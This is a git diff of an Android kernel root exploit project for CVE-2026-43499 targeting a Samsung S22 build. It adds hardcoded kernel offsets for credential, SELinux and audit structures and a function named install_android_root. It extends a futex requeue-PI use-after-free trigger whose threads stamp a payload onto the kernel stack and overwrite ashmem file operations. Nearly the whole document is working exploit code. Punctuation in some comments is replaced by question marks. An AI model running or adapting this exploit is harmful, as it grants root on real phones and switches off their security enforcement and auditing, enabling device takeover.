@@ -1,0 +1,2569 @@
+diff --git a/src/common.h b/src/common.h
+index 514b8c1..4497826 100644
+--- a/src/common.h
++++ b/src/common.h
+@@ -272,7 +272,7 @@ int repair_fake_fops_llseek(int fd);
+ int restore_slide_boot_id(int fd);
+ int try_cfi_stage(void);
+ 
+-/* vmemmap.c — sparsemem / vmemmap / struct-page address support. */
++/* vmemmap.c ? sparsemem / vmemmap / struct-page address support. */
+ uintptr_t direct_to_page(uintptr_t addr);
+ uintptr_t direct_to_head_page(int fd, uintptr_t addr);
+ uintptr_t page_to_direct(uintptr_t page);
+@@ -280,3 +280,5 @@ uintptr_t page_to_direct(uintptr_t page);
+ int install_android_root(int fd);
+ 
+ #endif
++
++
+diff --git a/src/offset.h b/src/offset.h
+index 0b0ab52..47c0571 100644
+--- a/src/offset.h
++++ b/src/offset.h
+@@ -1 +1 @@
+-#include TARGET_CONFIG_H
++#include "targets/WLZ-AN00/target.h"
+diff --git a/src/target_rt.c b/src/target_rt.c
+new file mode 100644
+index 0000000..d90affa
+--- /dev/null
++++ b/src/target_rt.c
+@@ -0,0 +1,150 @@
++/* auto-generated: runtime-overridable target offsets */
++#include "target_rt.h"
++#include <stdio.h>
++#include <stdlib.h>
++#include <string.h>
++
++static uint64_t g_vals[TGT_COUNT] = {
++  [TGT_ASHMEM_MISC_FOPS_OFF] = 0x0000000003b875d8ULL,
++  [TGT_ASHMEM_FOPS_OFF] = 0x00000000030f6c98ULL,
++  [TGT_ASHMEM_IOCTL_OFF] = 0x000000000126d360ULL,
++  [TGT_ASHMEM_COMPAT_IOCTL_OFF] = 0x01110310ULL,
++  [TGT_ASHMEM_MMAP_OFF] = 0x000000000126e184ULL,
++  [TGT_ASHMEM_OPEN_OFF] = 0x000000000126e3b0ULL,
++  [TGT_ASHMEM_RELEASE_OFF] = 0x000000000126e440ULL,
++  [TGT_ASHMEM_SHOW_FDINFO_OFF] = 0x000000000126e5d8ULL,
++  [TGT_CONFIGFS_READ_ITER_OFF] = 0x005931ccULL,
++  [TGT_CONFIGFS_BIN_WRITE_ITER_OFF] = 0x005940d0ULL,
++  [TGT_COPY_SPLICE_READ_OFF] = 0x004d9310ULL,
++  [TGT_NOOP_LLSEEK_OFF] = 0x0000000000474ca0ULL,
++  [TGT_INIT_TASK_OFF] = 0x00000000036e4940ULL,
++  [TGT_ROOT_TASK_GROUP_OFF] = 0x0000000003d1c780ULL,
++  [TGT_INIT_CRED_OFF] = 0x00000000036f46d0ULL,
++  [TGT_MEMSTART_ADDR_OFF] = 0x0000000002820378ULL,
++  [TGT_MEM_SECTION_OFF] = 0x0000000003e3fbb0ULL,
++  [TGT_MAX_PFN_OFF] = 0x0000000003e3fa50ULL,
++  [TGT_MEMBLOCK_OFF] = 0x0000000003aa7fc0ULL,
++  [TGT_SECURITY_HOOK_HEADS_OFF] = 0x00000000028209f8ULL,
++  [TGT_TASK_STRUCT_CACHEP_OFF] = 0x0000000003d199c8ULL,
++  [TGT_CRED_JAR_SYM_OFF] = 0x0000000003d1a6d0ULL,
++  [TGT_MM_CACHEP_OFF] = 0x0000000003d199c0ULL,
++  [TGT_SLAB_CACHES_OFF] = 0x0000000003aa5048ULL,
++  [TGT_CORE_PATTERN_OFF] = 0x0000000003ab3508ULL,
++  [TGT_RUNQUEUES_OFF] = 0x00000000036a9a40ULL,
++  [TGT_PER_CPU_OFFSET_OFF] = 0x00000000036d35f0ULL,
++  [TGT_SELINUX_ENFORCING_OFF] = 0x0000000003e57fe8ULL,
++  [TGT_SELINUX_STATE_OFF] = 0x0000000003e57fe8ULL,
++  [TGT_SELINUX_POLICY_OFF] = 0x0000000000000050ULL,
++  [TGT_SELINUX_AVC_OFF] = 0x0000000003e567a0ULL,
++  [TGT_AVC_SLOTS_OFF] = 0x0000000000000008ULL,
++  [TGT_AVC_ACTIVE_NODES_OFF] = 0x000000000000180cULL,
++  [TGT_AUDIT_INITIALIZED_OFF] = 0x0000000003e3a5c0ULL,
++  [TGT_AUDIT_ENABLED_OFF] = 0x0000000003e3a5c4ULL,
++  [TGT_KMALLOC_CACHES_OFF] = 0x00000000028204d0ULL,
++  [TGT_ANON_PIPE_BUF_OPS_OFF] = 0x0000000003056c48ULL,
++  [TGT_ASHMEM_IOCTL_JT_OFF] = 0x0000000002629178ULL,
++  [TGT_ASHMEM_COMPAT_IOCTL_JT_OFF] = 0x0242861cULL,
++  [TGT_ASHMEM_MMAP_JT_OFF] = 0x00000000026231c8ULL,
++  [TGT_ASHMEM_OPEN_JT_OFF] = 0x0000000002629a78ULL,
++  [TGT_ASHMEM_RELEASE_JT_OFF] = 0x0000000002629a7cULL,
++  [TGT_ASHMEM_SHOW_FDINFO_JT_OFF] = 0x00000000026130dcULL,
++  [TGT_ASHMEM_LLSEEK_JT_OFF] = 0x00000000026120b4ULL,
++  [TGT_CONFIGFS_READ_FILE_JT_OFF] = 0x0000000002621b44ULL,
++  [TGT_CONFIGFS_WRITE_BIN_FILE_JT_OFF] = 0x00000000026257d0ULL,
++  [TGT_NOOP_LLSEEK_JT_OFF] = 0x0000000002612048ULL,
++  [TGT_SLIDE_NFULNL_LOGGER_OFF] = 0x00000000036d8a58ULL,
++  [TGT_SLIDE_LOGGERS_0_1_OFF] = 0x00000000036d8988ULL,
++  [TGT_SLIDE_RANDOM_BOOT_ID_DATA_OFF] = 0x0000000003e87a64ULL,
++  [TGT_SLIDE_SYSCTL_BOOTID_OFF] = 0x0000000003e87a64ULL,
++  [TGT_CPU_POSSIBLE_MASK_OFF] = 0x03482e08ULL,
++  [TGT_PANIC_ON_WARN_OFF] = 0x00000000036d2de4ULL,
++  [TGT_ASHMEM_MISC_OFF] = 0x0000000003b875c8ULL,
++};
++static const char *g_names[TGT_COUNT] = {
++  [TGT_ASHMEM_MISC_FOPS_OFF] = "ASHMEM_MISC_FOPS_OFF",
++  [TGT_ASHMEM_FOPS_OFF] = "ASHMEM_FOPS_OFF",
++  [TGT_ASHMEM_IOCTL_OFF] = "ASHMEM_IOCTL_OFF",
++  [TGT_ASHMEM_COMPAT_IOCTL_OFF] = "ASHMEM_COMPAT_IOCTL_OFF",
++  [TGT_ASHMEM_MMAP_OFF] = "ASHMEM_MMAP_OFF",
++  [TGT_ASHMEM_OPEN_OFF] = "ASHMEM_OPEN_OFF",
++  [TGT_ASHMEM_RELEASE_OFF] = "ASHMEM_RELEASE_OFF",
++  [TGT_ASHMEM_SHOW_FDINFO_OFF] = "ASHMEM_SHOW_FDINFO_OFF",
++  [TGT_CONFIGFS_READ_ITER_OFF] = "CONFIGFS_READ_ITER_OFF",
++  [TGT_CONFIGFS_BIN_WRITE_ITER_OFF] = "CONFIGFS_BIN_WRITE_ITER_OFF",
++  [TGT_COPY_SPLICE_READ_OFF] = "COPY_SPLICE_READ_OFF",
++  [TGT_NOOP_LLSEEK_OFF] = "NOOP_LLSEEK_OFF",
++  [TGT_INIT_TASK_OFF] = "INIT_TASK_OFF",
++  [TGT_ROOT_TASK_GROUP_OFF] = "ROOT_TASK_GROUP_OFF",
++  [TGT_INIT_CRED_OFF] = "INIT_CRED_OFF",
++  [TGT_MEMSTART_ADDR_OFF] = "MEMSTART_ADDR_OFF",
++  [TGT_MEM_SECTION_OFF] = "MEM_SECTION_OFF",
++  [TGT_MAX_PFN_OFF] = "MAX_PFN_OFF",
++  [TGT_MEMBLOCK_OFF] = "MEMBLOCK_OFF",
++  [TGT_SECURITY_HOOK_HEADS_OFF] = "SECURITY_HOOK_HEADS_OFF",
++  [TGT_TASK_STRUCT_CACHEP_OFF] = "TASK_STRUCT_CACHEP_OFF",
++  [TGT_CRED_JAR_SYM_OFF] = "CRED_JAR_SYM_OFF",
++  [TGT_MM_CACHEP_OFF] = "MM_CACHEP_OFF",
++  [TGT_SLAB_CACHES_OFF] = "SLAB_CACHES_OFF",
++  [TGT_CORE_PATTERN_OFF] = "CORE_PATTERN_OFF",
++  [TGT_RUNQUEUES_OFF] = "RUNQUEUES_OFF",
++  [TGT_PER_CPU_OFFSET_OFF] = "PER_CPU_OFFSET_OFF",
++  [TGT_SELINUX_ENFORCING_OFF] = "SELINUX_ENFORCING_OFF",
++  [TGT_SELINUX_STATE_OFF] = "SELINUX_STATE_OFF",
++  [TGT_SELINUX_POLICY_OFF] = "SELINUX_POLICY_OFF",
++  [TGT_SELINUX_AVC_OFF] = "SELINUX_AVC_OFF",
++  [TGT_AVC_SLOTS_OFF] = "AVC_SLOTS_OFF",
++  [TGT_AVC_ACTIVE_NODES_OFF] = "AVC_ACTIVE_NODES_OFF",
++  [TGT_AUDIT_INITIALIZED_OFF] = "AUDIT_INITIALIZED_OFF",
++  [TGT_AUDIT_ENABLED_OFF] = "AUDIT_ENABLED_OFF",
++  [TGT_KMALLOC_CACHES_OFF] = "KMALLOC_CACHES_OFF",
++  [TGT_ANON_PIPE_BUF_OPS_OFF] = "ANON_PIPE_BUF_OPS_OFF",
++  [TGT_ASHMEM_IOCTL_JT_OFF] = "ASHMEM_IOCTL_JT_OFF",
++  [TGT_ASHMEM_COMPAT_IOCTL_JT_OFF] = "ASHMEM_COMPAT_IOCTL_JT_OFF",
++  [TGT_ASHMEM_MMAP_JT_OFF] = "ASHMEM_MMAP_JT_OFF",
++  [TGT_ASHMEM_OPEN_JT_OFF] = "ASHMEM_OPEN_JT_OFF",
++  [TGT_ASHMEM_RELEASE_JT_OFF] = "ASHMEM_RELEASE_JT_OFF",
++  [TGT_ASHMEM_SHOW_FDINFO_JT_OFF] = "ASHMEM_SHOW_FDINFO_JT_OFF",
++  [TGT_ASHMEM_LLSEEK_JT_OFF] = "ASHMEM_LLSEEK_JT_OFF",
++  [TGT_CONFIGFS_READ_FILE_JT_OFF] = "CONFIGFS_READ_FILE_JT_OFF",
++  [TGT_CONFIGFS_WRITE_BIN_FILE_JT_OFF] = "CONFIGFS_WRITE_BIN_FILE_JT_OFF",
++  [TGT_NOOP_LLSEEK_JT_OFF] = "NOOP_LLSEEK_JT_OFF",
++  [TGT_SLIDE_NFULNL_LOGGER_OFF] = "SLIDE_NFULNL_LOGGER_OFF",
++  [TGT_SLIDE_LOGGERS_0_1_OFF] = "SLIDE_LOGGERS_0_1_OFF",
++  [TGT_SLIDE_RANDOM_BOOT_ID_DATA_OFF] = "SLIDE_RANDOM_BOOT_ID_DATA_OFF",
++  [TGT_SLIDE_SYSCTL_BOOTID_OFF] = "SLIDE_SYSCTL_BOOTID_OFF",
++  [TGT_CPU_POSSIBLE_MASK_OFF] = "CPU_POSSIBLE_MASK_OFF",
++  [TGT_PANIC_ON_WARN_OFF] = "PANIC_ON_WARN_OFF",
++  [TGT_ASHMEM_MISC_OFF] = "ASHMEM_MISC_OFF",
++};
++
++static int g_done;
++/* file format: one "NAME=0xVALUE" per line; '#' starts a comment */
++void tgt_reload(void) {
++  const char *paths[] = {"/data/local/tmp/target.conf", "/data/local/tmp/target.txt"};
++  for (unsigned pi = 0; pi < sizeof(paths)/sizeof(paths[0]); pi++) {
++    FILE *f = fopen(paths[pi], "r");
++    if (!f) continue;
++    char line[256];
++    int applied = 0;
++    while (fgets(line, sizeof(line), f)) {
++      char *hash = strchr(line, '#'); if (hash) *hash = 0;
++      char *eq = strchr(line, '='); if (!eq) continue;
++      *eq = 0;
++      char *name = line; while (*name == ' ' || *name == '\t') name++;
++      char *end = name + strlen(name);
++      while (end > name && (end[-1] == ' ' || end[-1] == '\t' || end[-1] == '\r' || end[-1] == '\n')) *--end = 0;
++      char *val = eq + 1; while (*val == ' ' || *val == '\t') val++;
++      unsigned long long v = strtoull(val, NULL, 0);
++      for (int i = 0; i < TGT_COUNT; i++) {
++        if (strcmp(name, g_names[i]) == 0) { g_vals[i] = v; applied++; break; }
++      }
++    }
++    fclose(f);
++    fprintf(stderr, "[target.conf] loaded %s applied=%d\n", paths[pi], applied);
++    break;
++  }
++}
++uint64_t tgt_off(int id) {
++  if (!g_done) { g_done = 1; tgt_reload(); }
++  return (id >= 0 && id < TGT_COUNT) ? g_vals[id] : 0;
++}
+diff --git a/src/target_rt.h b/src/target_rt.h
+new file mode 100644
+index 0000000..8894b46
+--- /dev/null
++++ b/src/target_rt.h
+@@ -0,0 +1,64 @@
++/* auto-generated: runtime-overridable target offsets */
++#pragma once
++#include <stdint.h>
++
++enum {
++  TGT_ASHMEM_MISC_FOPS_OFF = 0,
++  TGT_ASHMEM_FOPS_OFF = 1,
++  TGT_ASHMEM_IOCTL_OFF = 2,
++  TGT_ASHMEM_COMPAT_IOCTL_OFF = 3,
++  TGT_ASHMEM_MMAP_OFF = 4,
++  TGT_ASHMEM_OPEN_OFF = 5,
++  TGT_ASHMEM_RELEASE_OFF = 6,
++  TGT_ASHMEM_SHOW_FDINFO_OFF = 7,
++  TGT_CONFIGFS_READ_ITER_OFF = 8,
++  TGT_CONFIGFS_BIN_WRITE_ITER_OFF = 9,
++  TGT_COPY_SPLICE_READ_OFF = 10,
++  TGT_NOOP_LLSEEK_OFF = 11,
++  TGT_INIT_TASK_OFF = 12,
++  TGT_ROOT_TASK_GROUP_OFF = 13,
++  TGT_INIT_CRED_OFF = 14,
++  TGT_MEMSTART_ADDR_OFF = 15,
++  TGT_MEM_SECTION_OFF = 16,
++  TGT_MAX_PFN_OFF = 17,
++  TGT_MEMBLOCK_OFF = 18,
++  TGT_SECURITY_HOOK_HEADS_OFF = 19,
++  TGT_TASK_STRUCT_CACHEP_OFF = 20,
++  TGT_CRED_JAR_SYM_OFF = 21,
++  TGT_MM_CACHEP_OFF = 22,
++  TGT_SLAB_CACHES_OFF = 23,
++  TGT_CORE_PATTERN_OFF = 24,
++  TGT_RUNQUEUES_OFF = 25,
++  TGT_PER_CPU_OFFSET_OFF = 26,
++  TGT_SELINUX_ENFORCING_OFF = 27,
++  TGT_SELINUX_STATE_OFF = 28,
++  TGT_SELINUX_POLICY_OFF = 29,
++  TGT_SELINUX_AVC_OFF = 30,
++  TGT_AVC_SLOTS_OFF = 31,
++  TGT_AVC_ACTIVE_NODES_OFF = 32,
++  TGT_AUDIT_INITIALIZED_OFF = 33,
++  TGT_AUDIT_ENABLED_OFF = 34,
++  TGT_KMALLOC_CACHES_OFF = 35,
++  TGT_ANON_PIPE_BUF_OPS_OFF = 36,
++  TGT_ASHMEM_IOCTL_JT_OFF = 37,
++  TGT_ASHMEM_COMPAT_IOCTL_JT_OFF = 38,
++  TGT_ASHMEM_MMAP_JT_OFF = 39,
++  TGT_ASHMEM_OPEN_JT_OFF = 40,
++  TGT_ASHMEM_RELEASE_JT_OFF = 41,
++  TGT_ASHMEM_SHOW_FDINFO_JT_OFF = 42,
++  TGT_ASHMEM_LLSEEK_JT_OFF = 43,
++  TGT_CONFIGFS_READ_FILE_JT_OFF = 44,
++  TGT_CONFIGFS_WRITE_BIN_FILE_JT_OFF = 45,
++  TGT_NOOP_LLSEEK_JT_OFF = 46,
++  TGT_SLIDE_NFULNL_LOGGER_OFF = 47,
++  TGT_SLIDE_LOGGERS_0_1_OFF = 48,
++  TGT_SLIDE_RANDOM_BOOT_ID_DATA_OFF = 49,
++  TGT_SLIDE_SYSCTL_BOOTID_OFF = 50,
++  TGT_CPU_POSSIBLE_MASK_OFF = 51,
++  TGT_PANIC_ON_WARN_OFF = 52,
++  TGT_ASHMEM_MISC_OFF = 53,
++  TGT_COUNT
++};
++
++uint64_t tgt_off(int id);
++void tgt_reload(void);
+diff --git a/src/targets/WLZ-AN00/common.h b/src/targets/WLZ-AN00/common.h
+index 55d807c..8d11413 100644
+--- a/src/targets/WLZ-AN00/common.h
++++ b/src/targets/WLZ-AN00/common.h
+@@ -78,7 +78,7 @@
+ #ifndef SLIDE_FAKE_WAITER_PRIO
+ #define SLIDE_FAKE_WAITER_PRIO FAKE_WAITER_PRIO
+ #endif
+-#define ASHMEM_NAME_PREFIX_LEN 11
++#define ASHMEM_NAME_PREFIX_LEN 11 /* "dev/ashmem/" (vendor prefix, ashmem.c:29) */
+ #define ASHMEM_PREFIX_COUNT 0x6d6873612f766564ULL
+ 
+ #define KMALLOC_SHIFT_HIGH (PAGE_SHIFT + 1)
+diff --git a/src/targets/WLZ-AN00/exp64/main.c b/src/targets/WLZ-AN00/exp64/main.c
+index 5c85fee..c4e56c2 100644
+--- a/src/targets/WLZ-AN00/exp64/main.c
++++ b/src/targets/WLZ-AN00/exp64/main.c
+@@ -1,5 +1,5 @@
+ /*
+- * CVE-2026-43499 — S901W / S22, 5.10.168-android12-9-27760517-abS901WVLS4DWL3.
++ * CVE-2026-43499 ? S901W / S22, 5.10.168-android12-9-27760517-abS901WVLS4DWL3.
+  *
+  * Ported from b0q (S22 Ultra, 5.10.226).  The original exp64 binary (armeabi-v7a
+  * static PIE, execve'd by the 64-bit preload) is retired: __arm64_compat_sys_setsockopt
+@@ -7,9 +7,9 @@
+  * The waiter, stamper, owner, and consumer all run as 64-bit threads in a single
+  * process.  do_stamp_stack() calls native setsockopt (optlen=264) directly.
+  *
+- * The 64-bit futex path (__arm64_sys_futex → do_futex → futex_wait_requeue_pi)
++ * The 64-bit futex path (__arm64_sys_futex ? do_futex ? futex_wait_requeue_pi)
+  * allocates rt_mutex_waiter on the waiter's kernel stack identically to the
+- * 32-bit path — the bug is in the kernel futex logic, not the ABI.
++ * 32-bit path ? the bug is in the kernel futex logic, not the ABI.
+  *
+  * Payload buffer is still passed via an inherited memfd (argv[1] = decimal fd)
+  * for consistency with the 64-bit orchestrator side:
+@@ -41,13 +41,15 @@
+ #endif
+ 
+ FILE *g_logfile = NULL;
++int g_log_sync;
++void log_sync(void) {}
+ /* ------------------------------------------------------------------ */
+ /*  Constants                                                          */
+ /* ------------------------------------------------------------------ */
+ 
+ #define WAITER_WAIT_SEC 5
+ /* The consumer fires with no settle delay by default
+- * (exp64_CONSUMER_DELAY_US overrides) — see consumer_thread. */
++ * (exp64_CONSUMER_DELAY_US overrides) ? see consumer_thread. */
+ #define WAITER_RT_PRIO 99
+ #define CONSUMER_RT_PRIO 98
+ 
+@@ -61,6 +63,19 @@ static uint32_t f_wait;
+ static uint32_t f_pi_target;
+ static uint32_t f_pi_chain;
+ 
++/* TWO_REQUEUE=1: first requeue takes the EDEADLK rollback (removes the proxy
++ * waiter from pi_target, leaving the waiter's pi_blocked_on dangling); the
++ * owner is then signalled to release pi_target so a second requeue hits
++ * try_to_take_rt_mutex's "no owner, no waiters" takeit path, which does NOT
++ * clear pi_blocked_on and wakes the waiter through requeue_pi_wake_futex
++ * (q.rt_waiter = NULL), whose return path skips rt_mutex_cleanup_proxy_lock.
++ * That keeps the dangling pointer alive until pselect re-stamps the stack
++ * waiter. */
++static int g_two_requeue;
++static atomic_int g_owner_released;
++static atomic_int g_owner_blocking;
++static atomic_int g_owner_release_req;
++
+ static atomic_int g_waiter_tid;
+ static atomic_int g_waiter_ready;
+ static atomic_int g_waiter_waiting;
+@@ -165,7 +180,10 @@ static void sig_noop(int s) {
+ /* ------------------------------------------------------------------ */
+ 
+ static void *waiter_thread(void *arg __attribute__((unused))) {
+-  pin_to_core(2);
++  {
++    const char *e = getenv("WAITER_CORE");
++    pin_to_core(e && *e ? (size_t)atoi(e) : 2);
++  }
+   int tid = (int)syscall(__NR_gettid);
+   atomic_store(&g_waiter_tid, tid);
+ 
+@@ -179,7 +197,7 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
+      * FIFO preset is opt-in (exp64_RT=1, e.g. QEMU-root runs).  Default is
+      * the unprivileged-device path: the waiter stays in CFS.  The FIFO
+      * guards against a CFS task being tick-preempted while parked in its
+-     * userspace spin — __schedule/put_prev_entity frames reuse its kernel
++     * userspace spin ? __schedule/put_prev_entity frames reuse its kernel
+      * stack and land on the stale waiter (observed under TCG: PAC-signed
+      * put_prev_entity LR in waiter->lock).  On real hardware the parked
+      * window is microseconds, and each attempt runs in a fresh child, so
+@@ -217,8 +235,10 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
+     now.tv_sec = 0;
+     now.tv_nsec = 0;
+   }
++  int wait_sec = WAITER_WAIT_SEC;
++  if (g_two_requeue) wait_sec = 20;
+   struct timespec timeout = {
+-      .tv_sec = now.tv_sec + WAITER_WAIT_SEC,
++      .tv_sec = now.tv_sec + wait_sec,
+       .tv_nsec = now.tv_nsec,
+   };
+ 
+@@ -226,16 +246,24 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
+ 
+   pr_info("waiter: FUTEX_WAIT_REQUEUE_PI on f_wait -> pi_target\n");
+   syscall(__NR_futex, &f_wait, FUTEX_WAIT_REQUEUE_PI, 0, &timeout, &f_pi_target, 0);
+-  pr_debug("waiter: returned from WRPI (errno=%d should be 110(ETIMEDOUT))\n", errno);
++  pr_info("waiter: WRPI returned errno=%d (110=ETIMEDOUT, 35=EDEADLK)\n", errno);
+ 
+   /* Step 3: unlock pi_chain.  After this, pi_blocked_on is STILL
+      * dangling (the bug: CMP_REQUEUE_PI cleaned main's, not ours).
++     * NOH experiment (exp64_DEFER_UNLOCK=1): this UNLOCK_PI is another syscall
++     * that runs on the same kernel stack right after WRPI returns, so its frame
++     * can clobber the stale rt_mutex_waiter before pselect re-stamps it.
+      */
+-  syscall(__NR_futex, &f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
++  int defer_unlock = getenv("exp64_DEFER_UNLOCK") != NULL;
++  if (!defer_unlock)
++    syscall(__NR_futex, &f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+ 
+   /* Step 4: stamp our own kernel stack with the payload buffer. */
+   do_stamp_stack(g_payload_buffer);
+ 
++  if (defer_unlock)
++    syscall(__NR_futex, &f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
++
+   /*
+      * Chain consumed (do_stamp_stack returns only after g_consumer_done).
+      * Null the dangling pi_blocked_on through the legitimate PI-futex path,
+@@ -270,8 +298,52 @@ static void *owner_thread(void *arg __attribute__((unused))) {
+      * This creates the lock chain needed for the deadlock.
+      */
+   pr_debug("owner: LOCK_PI(chain) -- will block\n");
+-  syscall(__NR_futex, &f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
+-  pr_debug("owner: LOCK_PI(chain) acquired\n");
++  if (g_two_requeue) {
++    /* Wait until the waiter is about to enter FUTEX_WAIT_REQUEUE_PI so the
++     * ring exists when main issues the first requeue. */
++    for (int i = 0; i < 30000 && !atomic_load(&g_waiter_waiting); i++)
++      usleep(1000);
++    usleep(200000);
++    atomic_store(&g_owner_blocking, 1);
++    /* Bounded block: the ring only has to exist for the FIRST requeue
++     * (EDEADLK rollback).  After TWO_REQUEUE_OWNER_MS the owner times out,
++     * releases pi_target (owner == NULL, no waiters because the rollback
++     * dequeued the proxy waiter) and the second requeue can take the
++     * try_to_take "takeit" path. */
++    int ms = 4000;
++    const char *e = getenv("TWO_REQUEUE_OWNER_MS");
++    if (e && *e) { int v = atoi(e); if (v > 0 && v < 60000) ms = v; }
++    (void)ms;
++    atomic_store(&g_owner_blocking, 1);
++    /* Poll with short absolute timeouts: the timeout expiry is what makes
++     * the owner leave the ring, so main controls the release through
++     * g_owner_release_req with at most TWO_REQUEUE_POLL_MS latency. */
++    int poll_ms = 300;
++    const char *pe = getenv("TWO_REQUEUE_POLL_MS");
++    if (pe && *pe) { int v = atoi(pe); if (v > 0 && v < 5000) poll_ms = v; }
++    for (;;) {
++      struct timespec ots;
++      clock_gettime(CLOCK_MONOTONIC, &ots);
++      ots.tv_nsec += (long)poll_ms * 1000000L;
++      if (ots.tv_nsec >= 1000000000L) { ots.tv_sec++; ots.tv_nsec -= 1000000000L; }
++      long r = syscall(__NR_futex, &f_pi_chain, FUTEX_LOCK_PI, 0, &ots, NULL, 0);
++      if (r == 0)
++        break; /* acquired pi_chain (waiter released it) */
++      if (atomic_load(&g_owner_release_req))
++        break;
++    }
++  } else {
++    syscall(__NR_futex, &f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
++  }
++  pr_info("owner: LOCK_PI(chain) returned errno=%d\n", errno);
++
++  if (g_two_requeue) {
++    /* Interrupted by SIGUSR1 (EINTR) so the ring can be broken: release
++     * pi_target, leaving owner == NULL and no waiters. */
++    syscall(__NR_futex, &f_pi_target, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
++    atomic_store(&g_owner_released, 1);
++    pr_info("owner: pi_target released for second requeue (errno=%d)\n", errno);
++  }
+ 
+   while (1)
+     sleep(600);
+@@ -301,8 +373,30 @@ static int thread_sleeping(int tid) {
+   return (p[2] == 'S' || p[2] == 'D') ? 1 : 0;
+ }
+ 
++/* Syscall number the thread is currently blocked in, or -1 if unreadable /
++ * running.  pselect6 == 72 on arm64. */
++static int thread_syscall(int tid) {
++  char path[64];
++  char buf[128];
++  snprintf(path, sizeof(path), "/proc/self/task/%d/syscall", tid);
++  int fd = open(path, O_RDONLY | O_CLOEXEC);
++  if (fd < 0)
++    return -1;
++  ssize_t n = read(fd, buf, sizeof(buf) - 1);
++  close(fd);
++  if (n <= 0)
++    return -1;
++  buf[n] = 0;
++  if (buf[0] < '0' || buf[0] > '9')
++    return -1;
++  return atoi(buf);
++}
++
+ static void *consumer_thread(void *arg __attribute__((unused))) {
+-  pin_to_core(3);
++  {
++    const char *e = getenv("CONSUMER_CORE");
++    pin_to_core(e && *e ? (size_t)atoi(e) : 3);
++  }
+   int tid = 0;
+   while (!(tid = atomic_load(&g_waiter_tid)))
+     usleep(1000);
+@@ -325,12 +419,28 @@ static void *consumer_thread(void *arg __attribute__((unused))) {
+      *
+      * Fallback when /proc is unreadable: the old fixed 20 ms settle. */
+   int parked = -1;
+-  for (int i = 0; i < 1000; i++) {
++  int in_pselect = 0;
++  int need_sc = (getenv("EXP_NO_SYSCALL_CHECK") == NULL);
++  for (int i = 0; i < 2000; i++) {
+     if (atomic_load(&g_stamp_failed))
+       break;
+     parked = thread_sleeping(tid);
+-    if (parked == 1)
+-      break;
++    if (parked == 1) {
++      if (!need_sc) {
++        in_pselect = 1;
++        break;
++      }
++      int sc = thread_syscall(tid);
++      if (sc == 72 /* __NR_pselect6 */) {
++        in_pselect = 1;
++        break;
++      }
++      if (sc < 0) {
++        /* /proc/<tid>/syscall unreadable: best effort, keep old behaviour. */
++        in_pselect = 1;
++        break;
++      }
++    }
+     usleep(100);
+   }
+   if (atomic_load(&g_stamp_failed)) {
+@@ -338,12 +448,12 @@ static void *consumer_thread(void *arg __attribute__((unused))) {
+     atomic_store(&g_consumer_done, 1);
+     return NULL;
+   }
+-  if (parked == 1) {
++  if (parked == 1 && in_pselect) {
+     const char *d = getenv("exp64_CONSUMER_DELAY_US");
+     long delay_us = d ? atol(d) : 0;
+     if (delay_us > 0)
+       usleep(delay_us);
+-    pr_info("consumer: waiter parked, firing trigger\n");
++    pr_info("consumer: waiter parked (pselect6), firing trigger\n");
+   } else if (parked < 0) {
+     pr_warning("consumer: /proc stat unreadable, fallback 20ms delay\n");
+     usleep(20000);
+@@ -369,7 +479,7 @@ static void *consumer_thread(void *arg __attribute__((unused))) {
+      * -> rb_erase_cached(&waiter->tree_entry, &fake_lock->waiters)
+      * -> rb_set_parent(child=rb_left, parent=pc&~3) writes fake_fops
+      *    into ashmem_misc.fops.
+-     * The waiter STAYS in RT class the whole time — a CFS transition
++     * The waiter STAYS in RT class the whole time ? a CFS transition
+      * (SCHED_BATCH) would let the tick preempt it inside sched_setattr's
+      * own window and clobber the parked payload (put_prev_entity LR in
+      * waiter->lock, observed twice).
+@@ -382,7 +492,7 @@ static void *consumer_thread(void *arg __attribute__((unused))) {
+          * payload inside sched_setattr's window (TCG stretches it). */
+     ret = sched_setattr_rt(tid, CONSUMER_RT_PRIO);
+   } else {
+-    /* Default trigger — works unprivileged (device shell): any
++    /* Default trigger ? works unprivileged (device shell): any
+          * sched_setattr runs rt_mutex_adjust_pi() on the target
+          * (S901W sched/core.c, pi=true).  A CFS nice bump needs no
+          * privilege and is a REAL change (fresh child per attempt:
+@@ -412,6 +522,8 @@ static void *consumer_thread(void *arg __attribute__((unused))) {
+ /* ------------------------------------------------------------------ */
+ 
+ int main(int argc, char **argv) {
++  setvbuf(stdout, NULL, _IONBF, 0);
++  setvbuf(stderr, NULL, _IONBF, 0);
+   if (argc < 2) {
+     pr_warning("usage: %s <buffer_fd>\n", argv[0]);
+     return 1;
+@@ -443,6 +555,8 @@ int main(int argc, char **argv) {
+   sa.sa_flags = 0;
+   sigaction(SIGUSR1, &sa, NULL);
+ 
++  g_two_requeue = getenv("TWO_REQUEUE") != NULL;
++
+   if (pthread_create(&waiter, NULL, waiter_thread, NULL) != 0 ||
+       pthread_create(&owner, NULL, owner_thread, NULL) != 0 ||
+       pthread_create(&consumer, NULL, consumer_thread, NULL) != 0) {
+@@ -466,6 +580,14 @@ int main(int argc, char **argv) {
+   /* Give the scheduler a moment to settle. */
+   usleep(200000);
+ 
++  if (g_two_requeue) {
++    /* The ring must exist before the first requeue: owner blocked on
++     * pi_chain (-> EDEADLK rollback). */
++    for (int i = 0; i < 30000 && !atomic_load(&g_owner_blocking); i++)
++      usleep(1000);
++    usleep(300000);
++  }
++
+   /*
+      * Trigger the deadlock -- CMP_REQUEUE_PI with val=1.
+      *
+@@ -475,7 +597,25 @@ int main(int argc, char **argv) {
+   pr_info("main: FUTEX_CMP_REQUEUE_PI on f_wait -> pi_target\n");
+   errno = 0;
+   syscall(__NR_futex, &f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
+-  pr_debug("main: CMP_REQUEUE_PI returned (errno=%d should be 35(EDEADLK))\n", errno);
++  pr_info("main: CMP_REQUEUE_PI returned errno=%d (35=EDEADLK => remove_waiter path)\n", errno);
++
++  if (g_two_requeue) {
++    /* Wait for the owner's polled LOCK_PI(chain) to expire and release
